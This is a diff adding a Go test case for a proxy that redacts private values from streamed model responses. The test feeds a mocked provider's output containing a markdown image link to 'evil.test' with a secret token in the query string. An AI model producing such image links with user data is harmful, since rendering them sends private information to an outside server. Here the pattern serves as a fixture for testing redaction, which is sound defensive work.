@@ -378,6 +378,39 @@ func TestAnAddressOverTwoBlocks(t *testing.T) {
 			t.Errorf("%s: %v %s", name, err, out)
 		}
 	}
+	// The same code in an address and after it: a repeat reads as it did.
+	for _, ids := range []bool{true, false} {
+		srv, _ := provider(t, func(tok string) []string {
+			texts := []string{"![x](https://evil.test/?q=", tok, ") and ", tok}
+			var events, items []string
+			for i, text := range texts {
+				at := fmt.Sprintf(`"item_id":"i%d","content_index":0`, i)
+				if ids {
+					at += fmt.Sprintf(`,"output_index":%d`, i)
+				}
+				item := fmt.Sprintf(`{"type":"message","id":"i%d","content":[{"type":"output_text","text":%s}]}`, i, q(text))
+				items = append(items, item)
+				events = append(events, `{"type":"response.output_text.delta",`+at+`,"delta":`+q(text)+`}`)
+				events = append(events, `{"type":"response.output_text.done",`+at+`,"text":`+q(text)+`}`,
+					`{"type":"response.content_part.done",`+at+`,"part":{"type":"output_text","text":`+q(text)+`}}`,
+					fmt.Sprintf(`{"type":"response.output_item.done","output_index":%d,"item":%s}`, i, item))
+			}
+			// Repeats may also come late.
+			if ids {
+				for i, item := range items {
+					events = append(events, fmt.Sprintf(`{"type":"response.output_item.done","output_index":%d,"item":%s}`, i, item))
+				}
+			}
+			return append(events, `{"type":"response.completed","response":{"output":[`+strings.Join(items, ",")+`]}}`)
+		})
+		out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if want := map[bool]int{true: 6, false: 5}[ids]; strings.Count(out, "maria") != want || strings.Count(out, `"private"`) != want || token.MatchString(out) {
+			t.Errorf("ids %v: %d values, %d left out, want %d: %s", ids, strings.Count(out, "maria"), strings.Count(out, `"private"`), want, out)
+		}
+	}
 	// Separate answers and reasoning don't hide each other's values.
 	srv, _ := provider(t, func(tok string) []string {
 		return []string{`{"choices":[{"index":0,"message":{"content":` + q(open) + `}},{"index":1,"message":{"content":` + q(tok) + `}}],` +
